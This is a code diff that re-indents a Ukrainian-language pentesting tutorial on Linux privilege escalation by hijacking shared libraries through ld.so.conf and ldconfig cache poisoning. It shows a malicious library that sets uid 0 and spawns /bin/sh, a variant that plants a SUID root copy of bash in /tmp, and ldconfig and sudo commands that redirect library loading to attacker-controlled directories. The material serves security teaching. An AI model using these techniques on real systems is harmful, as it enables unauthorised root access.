@@ -15,9 +15,9 @@
 #include "libcustom.h"
 
 int main(){
-printf("Welcome to my amazing application!\n");
-vuln_func();
-return 0;
+    printf("Welcome to my amazing application!\n");
+    vuln_func();
+    return 0;
 }
 ```
 {{#endtab}}
@@ -36,7 +36,7 @@ void vuln_func();
 
 void vuln_func()
 {
-puts("Hi");
+    puts("Hi");
 }
 ```
 {{#endtab}}
@@ -52,10 +52,10 @@ puts("Hi");
 Перевірте, що _libcustom.so_ **завантажується** з _/usr/lib_ і що ви можете **виконати** binary.
 ```
 $ ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007ffc9a1f7000)
-libcustom.so => /usr/lib/libcustom.so (0x00007fb27ff4d000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fb27fb83000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fb28014f000)
+	linux-vdso.so.1 =>  (0x00007ffc9a1f7000)
+	libcustom.so => /usr/lib/libcustom.so (0x00007fb27ff4d000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fb27fb83000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007fb28014f000)
 
 $ ./sharedvuln
 Welcome to my amazing application!
@@ -141,10 +141,10 @@ echo "/home/ubuntu/lib" | sudo tee /etc/ld.so.conf.d/privesc.conf
 #include <sys/types.h>
 
 void vuln_func(void){
-setgid(0);
-setuid(0);
-puts("I'm the bad library");
-system("/bin/sh");
+    setgid(0);
+    setuid(0);
+    puts("I'm the bad library");
+    system("/bin/sh");
 }
 ```
 Якщо ви очікуєте, що пізніше **root** (або інший привілейований обліковий запис) виконає вразливий бінарний файл, зазвичай краще залишити **артефакт, що належить root**, замість запуску інтерактивної оболонки. Наприклад:
@@ -158,10 +158,10 @@ system("cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash");
 Після цього **повторно перевірте**, звідки виконуваний файл `sharedvuln` завантажує бібліотеку `libcustom.so`:
 ```c
 $ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007ffeee766000)
-libcustom.so => /home/ubuntu/lib/libcustom.so (0x00007f3f27c1a000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f3f27850000)
-/lib64/ld-linux-x86-64.so.2 (0x00007f3f27e1c000)
+	linux-vdso.so.1 =>  (0x00007ffeee766000)
+	libcustom.so => /home/ubuntu/lib/libcustom.so (0x00007f3f27c1a000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f3f27850000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007f3f27e1c000)
 ```
 Як бачите, він **завантажує його з `/home/ubuntu/lib`**, і якщо будь-який користувач його виконає, буде запущено shell:
 ```c
@@ -185,7 +185,7 @@ find /home/ubuntu/lib/glibc-hwcaps -type d -writable -ls 2>/dev/null
 # Example for a host that reports x86-64-v3 as supported
 mkdir -p /home/ubuntu/lib/glibc-hwcaps/x86-64-v3
 gcc -shared -fPIC -Wl,-soname,libcustom.so \
--o /home/ubuntu/lib/glibc-hwcaps/x86-64-v3/libcustom.so libcustom.c
+  -o /home/ubuntu/lib/glibc-hwcaps/x86-64-v3/libcustom.so libcustom.c
 sudo ldconfig
 ldconfig -p | grep -F libcustom.so
 "$interp" --list ./sharedvuln | grep -F libcustom.so
@@ -217,10 +217,10 @@ echo "/tmp" > conf/evil.conf
 sudo ldconfig -f fake.ld.so.conf
 
 ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007fffa2dde000)
-libcustom.so => /tmp/libcustom.so (0x00007fcb07756000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fcb0738c000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fcb07958000)
+	linux-vdso.so.1 =>  (0x00007fffa2dde000)
+	libcustom.so => /tmp/libcustom.so (0x00007fcb07756000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fcb0738c000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007fcb07958000)
 ```
 **Як бачите, маючи sudo privileges для `ldconfig`, можна використати ту саму вразливість.** Деталі опцій мають значення під час оцінювання обмеженого правила sudo: `-f` вибирає іншу конфігурацію, але все одно перебудовує `/etc/ld.so.cache`; `-C` перенаправляє кеш в інше місце; `-N` забороняє перебудову кешу; а `-X` забороняє оновлення links, але **все одно перебудовує кеш, якщо не використовується разом із `-N`**. `-n` означає `-N`, тому може оновлювати links у вказаних директоріях, але не може отруїти кеш; `-r` працює нижче альтернативного root і зазвичай не змінює кеш хоста.<sup>[[2]](#references)</sup>
 
@@ -230,7 +230,7 @@ libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fcb0738c000)
 ```bash
 # Build a valid cache as the unprivileged user. -X avoids changing symlinks.
 /sbin/ldconfig -X -f /dev/null -t /dev/null \
--C /tmp/evil.ld.so.cache /tmp
+  -C /tmp/evil.ld.so.cache /tmp
 /sbin/ldconfig -p -C /tmp/evil.ld.so.cache | grep -F libcustom.so
 
 # Dangerous when sudo permits ldconfig with attacker-selected arguments.
